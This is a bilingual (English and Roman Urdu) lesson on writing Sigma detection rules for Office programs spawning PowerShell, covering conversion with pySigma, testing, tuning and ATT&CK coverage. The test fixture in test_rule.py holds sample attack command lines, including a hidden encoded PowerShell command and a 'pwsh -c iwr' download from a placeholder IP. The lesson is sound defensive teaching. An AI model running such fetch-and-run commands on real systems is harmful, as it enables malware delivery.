@@ -1,0 +1,814 @@
+---
+title: "Writing Detection Rules (Sigma)"
+summary: "Sigma is an open, vendor-neutral format for detection rules: you describe what suspicious activity looks like in a short YAML file once, and tools convert it into the query language of Splunk, Microsoft Sentinel and Defender, Elastic, QRadar and many others. Learn from zero how a Sigma rule is built (metadata, logsource, detection selections with field modifiers, the condition, false positives, level and ATT&CK tags), how conversion with pySigma backends and processing pipelines works, how to write rules that catch behaviour rather than one sample, and how to test and tune them like code. Then write a rule for Word, Excel or Outlook starting PowerShell and convert it into Splunk SPL, Microsoft Defender KQL and SQL with pySigma. Next test it against labelled sample events, find a false positive from an approved add-in, add a narrow exclusion and confirm it still catches both malicious samples. Includes linting rule metadata and mapping rules to priority ATT&CK techniques to find gaps. Verified with pySigma 0.11 and Python 3.13."
+level: intermediate
+minutes: 35
+prerequisites: ["SIEM Fundamentals", "The Cyber Kill Chain and MITRE ATT&CK"]
+tags: ["security", "SOC", "detection engineering", "Sigma", "SIEM"]
+---
+
+<BigIdea>
+<Tr>
+<En>
+Every SIEM has its own query language, so a detection written for Splunk doesn't run in Microsoft Sentinel or Elastic, and the knowledge locked inside one team's rules is hard to share. **Sigma** fixes that: it's an open **YAML format for detection rules** that describes **what to look for** without saying **how a particular product searches**. A rule has **metadata** (title, ID, status, author, description, references), a **logsource** that says which kind of log it applies to (for example `category: process_creation`, `product: windows`), a **detection** section with named **selections** that match field values, using **modifiers** like `endswith`, `contains`, `startswith`, `re` or `all`, and a **condition** that combines selections with `and`, `or` and `not` (for example `parent and child and not approved`). It also records **falsepositives**, a severity **level** and **tags** such as MITRE ATT&CK techniques. Tools like **pySigma** and the `sigma` command line then **convert** the rule with a **backend** for each platform, and **processing pipelines** map generic field names to the platform's own (Sysmon's `ParentImage` becomes Defender's `InitiatingProcessFolderPath`). Writing good rules is engineering: target **behaviour** that attackers can't easily change rather than one file name or hash, **test** against known-bad and known-good data, add **narrow exclusions** for verified false positives instead of weakening the whole rule, keep rules in **version control** with reviews, and map them to ATT&CK to see coverage. The public SigmaHQ repository has thousands of community rules to start from.
+</En>
+<Ur>
+Har SIEM ki apni query language hai, isliye Splunk ke liye likha detection Microsoft Sentinel ya Elastic me nahi chalta, aur ek team ke rules me band ilm share karna mushkil hai. **Sigma** ye hal karta: ye **detection rules ka khula YAML format** hai jo batata **kya dhoondna hai** baghair ye kahe ke **koi khaas product kaise search karta**. Rule me **metadata** (title, ID, status, author, description, references), **logsource** jo batata ke ye kis qism ke log par lagta (maslan `category: process_creation`, `product: windows`), **detection** hissa jis me naam wali **selections** field values milati, `endswith`, `contains`, `startswith`, `re` ya `all` jaise **modifiers** ke saath, aur **condition** jo selections ko `and`, `or` aur `not` se jorti (maslan `parent and child and not approved`). Ye **falsepositives**, severity **level** aur MITRE ATT&CK techniques jaise **tags** bhi record karta. Phir **pySigma** aur `sigma` command line jaise tools har platform ke **backend** se rule **convert** karte, aur **processing pipelines** aam field names ko platform ke apne names se jorti (Sysmon ka `ParentImage` Defender ka `InitiatingProcessFolderPath` ban jata). Achhe rules likhna engineering hai: aise **rawaiye** ko nishana banayen jo hamla awar aasaani se na badal sake, ek file name ya hash ko nahi, jaane bure aur jaane achhe data par **test** karein, tasdeeq shuda false positives ke liye poora rule kamzor karne ke bajaye **tang exclusions** jorein, rules ko reviews ke saath **version control** me rakhein, aur coverage dekhne ke liye unhe ATT&CK se jorein. Public SigmaHQ repository me shuru karne ke liye hazaron community rules hain.
+</Ur>
+</Tr>
+</BigIdea>
+
+## At a glance
+
+<Glance>
+<What>
+<Tr>
+<En>
+
+| Part of a rule | Purpose | Example |
+| --- | --- | --- |
+| **title, id, status** | identify and track the rule | experimental, test, stable |
+| **logsource** | which logs it applies to | process_creation on windows |
+| **selection** | field values to match | `ParentImage endswith WINWORD.EXE` |
+| **modifiers** | how to compare | endswith, contains, startswith, re, all |
+| **condition** | combine selections | `parent and child and not filter` |
+| **falsepositives** | known benign causes | approved add-ins |
+| **level** | severity | low, medium, high, critical |
+| **tags** | ATT&CK mapping | attack.t1059.001 |
+
+</En>
+<Ur>
+
+| Rule ka hissa | Maqsad | Misaal |
+| --- | --- | --- |
+| **title, id, status** | rule pehchanna aur track karna | experimental, test, stable |
+| **logsource** | kin logs par lagta | windows par process_creation |
+| **selection** | milane wali field values | `ParentImage endswith WINWORD.EXE` |
+| **modifiers** | kaise milana | endswith, contains, startswith, re, all |
+| **condition** | selections jorna | `parent and child and not filter` |
+| **falsepositives** | jaani bezarar wajahen | manzoor add-ins |
+| **level** | severity | low, medium, high, critical |
+| **tags** | ATT&CK se jorna | attack.t1059.001 |
+
+</Ur>
+</Tr>
+</What>
+<Why>
+<Tr>
+<En>
+
+- Write once, run on any SIEM, and survive a change of vendor.
+- Share and reuse detections across teams and the community.
+- Rules as plain text files can be reviewed, tested and versioned like code.
+
+</En>
+<Ur>
+
+- Ek dafa likhein, har SIEM par chalayen, aur vendor badalne par bhi bachayen.
+- Detections teams aur community me share aur dobara istemal karein.
+- Saadi text files ke taur par rules code ki tarah review, test aur version ho sakte.
+
+</Ur>
+</Tr>
+</Why>
+<When>
+<Tr>
+<En>
+
+| Situation | Approach |
+| --- | --- |
+| New detection idea | check SigmaHQ for an existing rule first |
+| Rule fires on a verified benign tool | narrow `not filter` on exact path or command, documented |
+| Many platforms or a planned migration | keep Sigma as the source, convert in CI |
+| Complex correlation or statistics | Sigma correlation rules or native SIEM queries |
+| Before enabling in production | test on sample logs and a week of historical data |
+
+</En>
+<Ur>
+
+| Halat | Tareeqa |
+| --- | --- |
+| Naya detection khayal | pehle SigmaHQ me mojooda rule dekhein |
+| Rule tasdeeq shuda bezarar tool par chale | bilkul path ya command par tang `not filter`, documented |
+| Kai platforms ya mansooba migration | Sigma ko source rakhein, CI me convert karein |
+| Pecheeda correlation ya statistics | Sigma correlation rules ya native SIEM queries |
+| Production me chalu karne se pehle | sample logs aur ek hafte ke purane data par test |
+
+</Ur>
+</Tr>
+</When>
+<How>
+<Tr>
+<En>
+
+```text
+pip install sigma-cli pysigma-backend-splunk
+sigma plugin list                                   # available backends and pipelines
+sigma convert -t splunk -p sysmon rules/office_powershell.yml
+sigma check rules/                                  # validate syntax and metadata
+```
+
+</En>
+<Ur>
+
+```text
+pip install sigma-cli pysigma-backend-splunk
+sigma plugin list                                   # available backends and pipelines
+sigma convert -t splunk -p sysmon rules/office_powershell.yml
+sigma check rules/                                  # validate syntax and metadata
+```
+
+</Ur>
+</Tr>
+</How>
+</Glance>
+
+## Picture it
+
+<Tr>
+<En>
+
+Think of **a recipe written in a universal format**.
+
+- The recipe says "200 g flour, 2 eggs, bake until golden", not "press button 3 on a Brand X oven" (**vendor-neutral rule**).
+- Each kitchen has a converter that turns it into instructions for its own oven and units (**backends and pipelines**).
+- The recipe lists what can go wrong: "may burn in fan ovens" (**falsepositives**).
+- Before it goes in the cookbook, it's cooked and tasted (**testing**). If one guest is allergic to nuts, you leave nuts out of **their** plate, not the whole dinner (**narrow exclusion**).
+- The cookbook is a shared binder with a history of every change (**version control, SigmaHQ**).
+
+</En>
+<Ur>
+
+**Aalami format me likhi recipe** socheyn.
+
+- Recipe kehti "200 g maida, 2 ande, sunehra hone tak bake karein", "Brand X oven par button 3 dabayen" nahi (**vendor-neutral rule**).
+- Har kitchen ke paas converter hai jo ise apne oven aur paimano ki hidayat me badalta (**backends aur pipelines**).
+- Recipe batati kya ghalat ho sakta: "fan ovens me jal sakti" (**falsepositives**).
+- Cookbook me jane se pehle ye pakayi aur chakhi jati (**testing**). Agar ek mehman ko meway se allergy ho, to **us ki** plate se meway nikalte, poore khane se nahi (**tang exclusion**).
+- Cookbook har tabdeeli ki history wala mushtarka binder hai (**version control, SigmaHQ**).
+
+</Ur>
+</Tr>
+
+## Words you'll see
+
+<Tr>
+<En>
+
+| Word | What it means | Example |
+| --- | --- | --- |
+| **Sigma** | Open YAML format for detection rules | SigmaHQ |
+| **Detection engineering** | Building and maintaining detections | rules as code |
+| **Logsource** | Kind of log a rule targets | process_creation |
+| **Selection** | Named set of field matches | parent, child |
+| **Modifier** | Comparison type after the field | `endswith` |
+| **Condition** | Logic combining selections | `a and not b` |
+| **Filter** | Selection used to exclude benign cases | approved add-in |
+| **Backend** | Converter for one platform | Splunk backend |
+| **Processing pipeline** | Field-name mapping for a platform | Sysmon to Defender |
+| **pySigma** | Python library for Sigma | `sigma convert` |
+| **Level** | Severity of a match | high |
+| **Coverage** | ATT&CK techniques with detections | 4 of 8 |
+
+</En>
+<Ur>
+
+| Lafz | Matlab | Misaal |
+| --- | --- | --- |
+| **Sigma** | Detection rules ka khula YAML format | SigmaHQ |
+| **Detection engineering** | Detections banana aur sambhalna | code ki tarah rules |
+| **Logsource** | Rule kis qism ke log par | process_creation |
+| **Selection** | Field matches ka naam wala majmua | parent, child |
+| **Modifier** | Field ke baad muqable ki qism | `endswith` |
+| **Condition** | Selections jorne ki logic | `a and not b` |
+| **Filter** | Bezarar cases nikalne wali selection | manzoor add-in |
+| **Backend** | Ek platform ka converter | Splunk backend |
+| **Processing pipeline** | Platform ke liye field names ki mapping | Sysmon se Defender |
+| **pySigma** | Sigma ki Python library | `sigma convert` |
+| **Level** | Match ki severity | high |
+| **Coverage** | Detections wali ATT&CK techniques | 8 me se 4 |
+
+</Ur>
+</Tr>
+
+## Learn it step by step
+
+<Walkthrough>
+
+<Step title="Write a Sigma rule and convert it for three platforms">
+
+<Tr>
+<En>
+`office_powershell.yml` detects a classic sign of a malicious document: Word, Excel or Outlook starting **PowerShell**. The `parent` selection matches the parent process path ending in an Office program, the `child` selection matches PowerShell (Windows PowerShell or PowerShell 7), and the condition requires both. The rule is tagged with ATT&CK technique T1059.001. `convert.py` uses pySigma to turn it into Splunk SPL, Microsoft Defender XDR's KQL (through a pipeline that renames fields) and SQL.
+</En>
+<Ur>
+`office_powershell.yml` malicious document ki ek purani nishani pakarta: Word, Excel ya Outlook ka **PowerShell** shuru karna. `parent` selection Office program par khatam hone wala parent process path milati, `child` selection PowerShell (Windows PowerShell ya PowerShell 7) milati, aur condition dono maangti. Rule ATT&CK technique T1059.001 se tagged hai. `convert.py` pySigma se ise Splunk SPL, Microsoft Defender XDR ki KQL (field names badalne wali pipeline ke zariye) aur SQL me badalti.
+</Ur>
+</Tr>
+
+```bash
+export UV_EXCLUDE_NEWER=2025-06-01T00:00:00Z
+uv venv -q --python 3.13 .venv 2>/dev/null
+uv pip install -q --python .venv "pysigma==0.11.23" "pysigma-backend-splunk==1.1.3" "pysigma-backend-kusto==0.4.3" "pysigma-backend-sqlite==0.2.0"
+cat > office_powershell.yml <<'EOF'
+title: Office application starts PowerShell
+id: 5f2c1d3e-0000-4000-8000-000000000001
+status: experimental
+description: Word, Excel or Outlook launching PowerShell, typical of a malicious macro or attachment
+author: DevGuide lesson
+date: 2026-12-07
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  parent:
+    ParentImage|endswith:
+      - '\WINWORD.EXE'
+      - '\EXCEL.EXE'
+      - '\OUTLOOK.EXE'
+  child:
+    Image|endswith:
+      - '\powershell.exe'
+      - '\pwsh.exe'
+  condition: parent and child
+falsepositives:
+  - Approved add-ins that run PowerShell scripts
+level: high
+tags:
+  - attack.execution
+  - attack.t1059.001
+EOF
+cat > convert.py <<'EOF'
+# One Sigma rule, converted into the query languages of three different platforms
+import sys
+from sigma.collection import SigmaCollection
+from sigma.backends.splunk import SplunkBackend
+from sigma.backends.kusto import KustoBackend
+from sigma.backends.sqlite import sqliteBackend
+from sigma.pipelines.microsoftxdr import microsoft_xdr_pipeline
+
+load = lambda: SigmaCollection.from_yaml(open(sys.argv[1]).read())   # fresh copy per backend
+rule = load()[0]
+print(f"rule: {rule.title} | level {rule.level} | tags {[str(t) for t in rule.tags]}")
+print("\nSplunk SPL:\n" + SplunkBackend().convert(load())[0])
+print("\nMicrosoft Defender XDR (KQL):\n" + KustoBackend(processing_pipeline=microsoft_xdr_pipeline()).convert(load())[0])
+print("\nSQLite:\n" + sqliteBackend().convert(load())[0])
+EOF
+.venv/bin/python convert.py office_powershell.yml
+```
+
+```text output
+rule: Office application starts PowerShell | level high | tags ['attack.execution', 'attack.t1059.001']
+
+Splunk SPL:
+ParentImage IN ("*\\WINWORD.EXE", "*\\EXCEL.EXE", "*\\OUTLOOK.EXE") Image IN ("*\\powershell.exe", "*\\pwsh.exe")
+
+Microsoft Defender XDR (KQL):
+DeviceProcessEvents
+| where (InitiatingProcessFolderPath endswith "\\WINWORD.EXE" or InitiatingProcessFolderPath endswith "\\EXCEL.EXE" or InitiatingProcessFolderPath endswith "\\OUTLOOK.EXE") and (FolderPath endswith "\\powershell.exe" or FolderPath endswith "\\pwsh.exe")
+
+SQLite:
+SELECT * FROM <TABLE_NAME> WHERE (ParentImage LIKE '%\\WINWORD.EXE' ESCAPE '\' OR ParentImage LIKE '%\\EXCEL.EXE' ESCAPE '\' OR ParentImage LIKE '%\\OUTLOOK.EXE' ESCAPE '\') AND (Image LIKE '%\\powershell.exe' ESCAPE '\' OR Image LIKE '%\\pwsh.exe' ESCAPE '\')
+```
+
+<Happened>
+<Tr>
+<En>
+
+- The same eleven lines of detection logic became three different queries. **Splunk** used `IN` lists with wildcards, **KQL** used `endswith`, and **SQL** used `LIKE` patterns with an escape character for the backslashes.
+- The Defender pipeline **renamed fields**: `ParentImage` and `Image` (Sysmon names) became `InitiatingProcessFolderPath` and `FolderPath`, and the query targets the `DeviceProcessEvents` table. That mapping is the hardest part to get right by hand, and pipelines do it consistently.
+- The SQL output contains a `<TABLE_NAME>` placeholder because the backend doesn't know your schema; we fill it in during testing.
+- The rule describes **behaviour** (an Office app spawning a shell), not a specific malicious file. Attackers can rename their document or change the payload easily; avoiding this parent-child pattern is much harder.
+
+</En>
+<Ur>
+
+- Detection logic ki wahi gyarah lines teen mukhtalif queries ban gayin. **Splunk** ne wildcards ke saath `IN` lists, **KQL** ne `endswith`, aur **SQL** ne backslashes ke liye escape character ke saath `LIKE` patterns istemal kiye.
+- Defender pipeline ne **fields ke naam badle**: `ParentImage` aur `Image` (Sysmon names) `InitiatingProcessFolderPath` aur `FolderPath` bane, aur query `DeviceProcessEvents` table ko nishana banati. Ye mapping haath se sahi karna sab se mushkil hissa hai, aur pipelines ise ek jaisa karti.
+- SQL output me `<TABLE_NAME>` placeholder hai kyunke backend aap ka schema nahi jaanta; testing ke dauran hum ise bharte.
+- Rule **rawaiya** bayan karta (Office app ka shell shuru karna), koi khaas malicious file nahi. Hamla awar apni document ka naam ya payload aasaani se badal sakte; is parent-child namoone se bachna kahin mushkil hai.
+
+</Ur>
+</Tr>
+</Happened>
+
+</Step>
+
+<Step title="Test the rule and tune out a false positive">
+
+<Tr>
+<En>
+`test_rule.py` loads five **labelled** sample events into SQLite: two malicious (Word running an encoded PowerShell command, Excel downloading a script), and three benign (an approved CRM add-in that runs a PowerShell script from Outlook, a user opening PowerShell from Explorer, and Word starting a printer helper). It converts each rule file to SQL and reports true positives, false positives and misses. The tuned version adds an `approved_addin` selection matching that add-in's exact command line and changes the condition to `parent and child and not approved_addin`.
+</En>
+<Ur>
+`test_rule.py` paanch **label wale** sample events SQLite me daalti: do malicious (Word ka encoded PowerShell command chalana, Excel ka script download karna), aur teen bezarar (Outlook se PowerShell script chalane wala manzoor CRM add-in, Explorer se user ka PowerShell kholna, aur Word ka printer helper shuru karna). Ye har rule file ko SQL me badal kar true positives, false positives aur chhoote hue batati. Tuned version us add-in ki bilkul command line milane wali `approved_addin` selection jorta aur condition ko `parent and child and not approved_addin` karta.
+</Ur>
+</Tr>
+
+```bash
+cat > test_rule.py <<'EOF'
+# Test a Sigma rule against labelled sample events before deploying it
+import sqlite3, sys
+from sigma.collection import SigmaCollection
+from sigma.backends.sqlite import sqliteBackend
+
+events = [  # (label, ParentImage, Image, CommandLine)
+    ("malicious", r"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -nop -w hidden -enc SQBFAFgA..."),
+    ("malicious", r"C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE", r"C:\Program Files\PowerShell\7\pwsh.exe", "pwsh -c iwr http://203.0.113.80/a.ps1"),
+    ("benign",    r"C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", r"powershell -File C:\Program Files\AcmeCRM\sync.ps1"),
+    ("benign",    r"C:\Windows\explorer.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell"),
+    ("benign",    r"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE", r"C:\Windows\System32\spool\drivers\x64\3\print.exe", "print.exe"),
+]
+db = sqlite3.connect(":memory:")
+db.execute("CREATE TABLE logs (label, ParentImage, Image, CommandLine)")
+db.executemany("INSERT INTO logs VALUES (?,?,?,?)", events)
+
+for path in sys.argv[1:]:
+    sql = sqliteBackend().convert(SigmaCollection.from_yaml(open(path).read()))[0].replace("<TABLE_NAME>", "logs")
+    hits = db.execute(sql).fetchall()
+    tp = sum(h[0] == "malicious" for h in hits); fp = len(hits) - tp
+    missed = sum(e[0] == "malicious" for e in events) - tp
+    print(f"{path}: {len(hits)} matches -> {tp} true positives, {fp} false positives, {missed} missed")
+    for h in hits:
+        print(f"   [{h[0]}] {h[1].split(chr(92))[-1]} -> {h[3][:45]}")
+EOF
+cat > office_powershell_tuned.yml <<'EOF'
+title: Office application starts PowerShell
+id: 5f2c1d3e-0000-4000-8000-000000000001
+status: test
+description: Word, Excel or Outlook launching PowerShell, excluding the approved CRM add-in
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  parent:
+    ParentImage|endswith: ['\WINWORD.EXE', '\EXCEL.EXE', '\OUTLOOK.EXE']
+  child:
+    Image|endswith: ['\powershell.exe', '\pwsh.exe']
+  approved_addin:
+    CommandLine: 'powershell -File C:\Program Files\AcmeCRM\sync.ps1'
+  condition: parent and child and not approved_addin
+level: high
+tags: [attack.execution, attack.t1059.001]
+EOF
+.venv/bin/python test_rule.py office_powershell.yml office_powershell_tuned.yml
+```
+
+```text output
+office_powershell.yml: 3 matches -> 2 true positives, 1 false positives, 0 missed
+   [malicious] WINWORD.EXE -> powershell -nop -w hidden -enc SQBFAFgA...
+   [malicious] EXCEL.EXE -> pwsh -c iwr http://203.0.113.80/a.ps1
+   [benign] OUTLOOK.EXE -> powershell -File C:\Program Files\AcmeCRM\syn
+office_powershell_tuned.yml: 2 matches -> 2 true positives, 0 false positives, 0 missed
+   [malicious] WINWORD.EXE -> powershell -nop -w hidden -enc SQBFAFgA...
+   [malicious] EXCEL.EXE -> pwsh -c iwr http://203.0.113.80/a.ps1
+```
+
+<Happened>
+<Tr>
+<En>
+
+- The original rule caught **both malicious** events and ignored PowerShell started from Explorer and Word starting a non-PowerShell program. Good precision already, but the approved CRM add-in fired it: **1 false positive**. In a company with 2,000 Outlook users running that add-in hourly, that's thousands of alerts a day.
+- The tuned rule excluded **only** that exact command line and kept **2 true positives, 0 false positives, 0 missed**. Because the filter is narrow, an attacker can't hide just by running PowerShell from Outlook; they'd need to reproduce the approved script's exact path.
+- Labelled test events are unit tests for detections. Keep them next to the rule, run them in CI on every change, and add a new sample whenever a false positive or a miss is found.
+- A broad exclusion like "ignore anything from OUTLOOK.EXE" would also have removed the false positive, and created a blind spot attackers could use.
+
+</En>
+<Ur>
+
+- Asal rule ne **dono malicious** events pakre aur Explorer se shuru PowerShell aur Word ka non-PowerShell program shuru karna nazar andaaz kiya. Pehle se achhi durusti, lekin manzoor CRM add-in ne ise chala diya: **1 false positive**. 2,000 Outlook users wali company me jahan woh add-in har ghante chalta, ye rozana hazaron alerts hain.
+- Tuned rule ne **sirf** wahi bilkul command line nikali aur **2 true positives, 0 false positives, 0 missed** rakhe. Kyunke filter tang hai, hamla awar sirf Outlook se PowerShell chala kar nahi chhup sakta; use manzoor script ka bilkul path dohrana parta.
+- Label wale test events detections ke unit tests hain. Inhe rule ke saath rakhein, har tabdeeli par CI me chalayen, aur jab bhi false positive ya chhoota case mile to naya sample jorein.
+- "OUTLOOK.EXE se kuch bhi nazar andaaz karo" jaisi chauri exclusion bhi false positive hata deti, aur aisi andhi jagah banati jo hamla awar istemal kar sakte.
+
+</Ur>
+</Tr>
+</Happened>
+
+</Step>
+
+</Walkthrough>
+
+## Common mistakes
+
+<Compare>
+<Bad title="Detecting one sample">
+
+```text
+detection:
+  sel:
+    CommandLine: 'powershell -nop -w hidden -enc SQBFAFgA...'   # one exact payload
+  condition: sel
+```
+
+</Bad>
+<Good title="Detecting the behaviour">
+
+```text
+detection:
+  parent: {ParentImage|endswith: ['\WINWORD.EXE', '\EXCEL.EXE']}
+  child:  {Image|endswith: ['\powershell.exe', '\pwsh.exe']}
+  condition: parent and child
+```
+
+</Good>
+</Compare>
+
+<Compare>
+<Bad title="Broad exclusions">
+
+```text
+filter:
+  ParentImage|endswith: '\OUTLOOK.EXE'      # silences every Outlook case, malicious ones too
+condition: parent and child and not filter
+```
+
+</Bad>
+<Good title="Narrow, documented exclusions">
+
+```text
+approved_addin:
+  CommandLine: 'powershell -File C:\Program Files\AcmeCRM\sync.ps1'   # ticket SOC-482, reviewed 2026-12
+condition: parent and child and not approved_addin
+```
+
+</Good>
+</Compare>
+
+<Tr>
+<En>
+
+More mistakes to avoid:
+
+- **No logsource category**, so converters can't choose the right table or fields.
+- **Skipping the field mapping**: a rule using Sysmon names silently matches nothing on another platform.
+- **Enabling rules untested** on historical data, flooding the queue on day one.
+- **Missing falsepositives and level**, leaving analysts guessing.
+- **Editing converted queries by hand** in the SIEM, so the Sigma source and production drift apart.
+
+</En>
+<Ur>
+
+Bachne wali mazeed ghaltiyan:
+
+- **Logsource category nahi**, taa ke converters sahi table ya fields na chun sakein.
+- **Field mapping chhorna**: Sysmon names wala rule doosre platform par khamoshi se kuch nahi milata.
+- **Purane data par bina test rules chalu karna**, pehle din queue bhar dena.
+- **Falsepositives aur level ghayab**, analysts ko andaze par chhorna.
+- **Convert hui queries SIEM me haath se badalna**, taa ke Sigma source aur production alag ho jayen.
+
+</Ur>
+</Tr>
+
+## Try it yourself
+
+<Challenge title="Lint Sigma rules before they go live">
+
+<Tr>
+<En>
+Write a small linter (run it with the lesson's `.venv/bin/python`, which has PyYAML) that checks each rule in a multi-document YAML string for the fields a SOC needs: title, id, logsource, detection with a condition, level and falsepositives, at least one ATT&CK technique tag, and a logsource with a category or service. Print OK or the list of problems for each rule.
+</En>
+<Ur>
+Chhota linter likhein (lesson ke `.venv/bin/python` se chalayen, jis me PyYAML hai) jo multi-document YAML string ke har rule me woh fields check kare jo SOC ko chahiyen: title, id, logsource, condition wala detection, level aur falsepositives, kam az kam ek ATT&CK technique tag, aur category ya service wala logsource. Har rule ke liye OK ya masail ki list print karein.
+</Ur>
+</Tr>
+
+<Solution>
+
+<Tr>
+<En>
+
+```text
+import yaml
+
+# Lint Sigma rules for the metadata a SOC needs before a rule goes live
+rules = yaml.safe_load_all("""
+title: Office application starts PowerShell
+id: 5f2c1d3e-0000-4000-8000-000000000001
+logsource: {category: process_creation, product: windows}
+detection: {sel: {Image|endswith: '\\\\powershell.exe'}, condition: sel}
+falsepositives: [Approved add-ins]
+level: high
+tags: [attack.execution, attack.t1059.001]
+---
+title: suspicious stuff
+logsource: {product: windows}
+detection: {sel: {CommandLine|contains: 'hack'}, condition: sel}
+level: critical
+""")
+REQUIRED = ["title", "id", "logsource", "detection", "level", "falsepositives"]
+for r in rules:
+    problems = [f"missing {k}" for k in REQUIRED if k not in r]
+    if not any(str(t).startswith("attack.t") for t in r.get("tags", [])):
+        problems.append("no ATT&CK technique tag")
+    if "category" not in r.get("logsource", {}) and "service" not in r.get("logsource", {}):
+        problems.append("logsource too vague (add category or service)")
+    if "condition" not in r.get("detection", {}):
+        problems.append("no condition")
+    print(f"{r['title']}: {'OK' if not problems else '; '.join(problems)}")
+
+# Office application starts PowerShell: OK
+# suspicious stuff: missing id; missing falsepositives; no ATT&CK technique tag; logsource too vague (add category or service)
+```
+
+`sigma check` from sigma-cli performs many such validations. Running a linter in CI keeps a rule repository consistent as more people contribute.
+
+</En>
+<Ur>
+
+```text
+import yaml
+
+# Lint Sigma rules for the metadata a SOC needs before a rule goes live
+rules = yaml.safe_load_all("""
+title: Office application starts PowerShell
+id: 5f2c1d3e-0000-4000-8000-000000000001
+logsource: {category: process_creation, product: windows}
+detection: {sel: {Image|endswith: '\\\\powershell.exe'}, condition: sel}
+falsepositives: [Approved add-ins]
+level: high
+tags: [attack.execution, attack.t1059.001]
+---
+title: suspicious stuff
+logsource: {product: windows}
+detection: {sel: {CommandLine|contains: 'hack'}, condition: sel}
+level: critical
+""")
+REQUIRED = ["title", "id", "logsource", "detection", "level", "falsepositives"]
+for r in rules:
+    problems = [f"missing {k}" for k in REQUIRED if k not in r]
+    if not any(str(t).startswith("attack.t") for t in r.get("tags", [])):
+        problems.append("no ATT&CK technique tag")
+    if "category" not in r.get("logsource", {}) and "service" not in r.get("logsource", {}):
+        problems.append("logsource too vague (add category or service)")
+    if "condition" not in r.get("detection", {}):
+        problems.append("no condition")
+    print(f"{r['title']}: {'OK' if not problems else '; '.join(problems)}")
+
+# Office application starts PowerShell: OK
+# suspicious stuff: missing id; missing falsepositives; no ATT&CK technique tag; logsource too vague (add category or service)
+```
+
+sigma-cli ka `sigma check` aisi bohat si validations karta. CI me linter chalana rule repository ko yaksaan rakhta jaise jaise zyada log hissa dalte.
+
+</Ur>
+</Tr>
+
+</Solution>
+
+</Challenge>
+
+<Challenge title="Map rules to ATT&CK and find gaps">
+
+<Tr>
+<En>
+You have four rules with ATT&CK tags and a list of eight techniques your threat model says matter most. Report how many priority techniques are covered and list each one as covered or a gap.
+</En>
+<Ur>
+Aap ke paas ATT&CK tags wale chaar rules aur aath techniques ki list hai jo aap ka threat model sab se ahem kehta. Batayen ke kitni tarjeehi techniques covered hain aur har ek ko covered ya gap ke taur par list karein.
+</Ur>
+</Tr>
+
+<Solution>
+
+<Tr>
+<En>
+
+```text
+# Which priority ATT&CK techniques do our rules cover?
+rule_tags = {
+    "Office application starts PowerShell": ["attack.t1059.001"],
+    "Password spray then success":           ["attack.t1110.003", "attack.t1078"],
+    "Audit log cleared":                     ["attack.t1070.001"],
+    "New service installed":                 ["attack.t1543.003"],
+}
+priority = {
+    "t1059.001": "PowerShell", "t1110.003": "Password spraying", "t1078": "Valid accounts",
+    "t1003.001": "LSASS memory dumping", "t1486": "Data encrypted for impact", "t1070.001": "Clear Windows event logs",
+    "t1021.001": "Remote Desktop", "t1567": "Exfiltration over web service",
+}
+covered = {t.removeprefix("attack.") for tags in rule_tags.values() for t in tags}
+print(f"coverage: {len(covered & priority.keys())} of {len(priority)} priority techniques")
+for tid, name in priority.items():
+    print(f"  {'covered' if tid in covered else 'GAP    '}  {tid.upper():<10} {name}")
+
+# coverage: 4 of 8 priority techniques
+#   covered  T1059.001  PowerShell
+#   covered  T1110.003  Password spraying
+#   covered  T1078      Valid accounts
+#   GAP      T1003.001  LSASS memory dumping
+#   GAP      T1486      Data encrypted for impact
+#   covered  T1070.001  Clear Windows event logs
+#   GAP      T1021.001  Remote Desktop
+#   GAP      T1567      Exfiltration over web service
+```
+
+The gaps (credential dumping, ransomware encryption, RDP lateral movement, exfiltration) become the detection engineering backlog. A tag only means a rule exists, so check that each covered technique's rule was actually tested.
+
+</En>
+<Ur>
+
+```text
+# Which priority ATT&CK techniques do our rules cover?
+rule_tags = {
+    "Office application starts PowerShell": ["attack.t1059.001"],
+    "Password spray then success":           ["attack.t1110.003", "attack.t1078"],
+    "Audit log cleared":                     ["attack.t1070.001"],
+    "New service installed":                 ["attack.t1543.003"],
+}
+priority = {
+    "t1059.001": "PowerShell", "t1110.003": "Password spraying", "t1078": "Valid accounts",
+    "t1003.001": "LSASS memory dumping", "t1486": "Data encrypted for impact", "t1070.001": "Clear Windows event logs",
+    "t1021.001": "Remote Desktop", "t1567": "Exfiltration over web service",
+}
+covered = {t.removeprefix("attack.") for tags in rule_tags.values() for t in tags}
+print(f"coverage: {len(covered & priority.keys())} of {len(priority)} priority techniques")
+for tid, name in priority.items():
+    print(f"  {'covered' if tid in covered else 'GAP    '}  {tid.upper():<10} {name}")
+
+# coverage: 4 of 8 priority techniques
+#   covered  T1059.001  PowerShell
+#   covered  T1110.003  Password spraying
+#   covered  T1078      Valid accounts
+#   GAP      T1003.001  LSASS memory dumping
+#   GAP      T1486      Data encrypted for impact
+#   covered  T1070.001  Clear Windows event logs
+#   GAP      T1021.001  Remote Desktop
+#   GAP      T1567      Exfiltration over web service
+```
+
+Gaps (credential dumping, ransomware encryption, RDP lateral movement, exfiltration) detection engineering ka backlog bante. Tag ka matlab sirf ye ke rule mojood hai, isliye check karein ke har covered technique ka rule waqai test hua.
+
+</Ur>
+</Tr>
+
+</Solution>
+
+</Challenge>
+
+## Quick quiz
+
+<Quiz>
+<Question q="What problem does Sigma solve?">
+<Option>It replaces SIEMs</Option>
+<Option correct>It describes detections once in a vendor-neutral format that converts to many SIEMs</Option>
+<Option>It collects logs</Option>
+<Explanation>Write once, convert for each platform.</Explanation>
+</Question>
+<Question q="What does a processing pipeline do?">
+<Option>Encrypts rules</Option>
+<Option correct>Maps generic field names to a platform's field names</Option>
+<Option>Schedules alerts</Option>
+<Explanation>ParentImage becomes InitiatingProcessFolderPath for Defender.</Explanation>
+</Question>
+<Question q="What does the condition parent and child and not approved_addin mean?">
+<Option>Match any of the three</Option>
+<Option correct>Match both selections except events matching the exclusion</Option>
+<Option>Match only the add-in</Option>
+<Explanation>Selections combine with boolean logic.</Explanation>
+</Question>
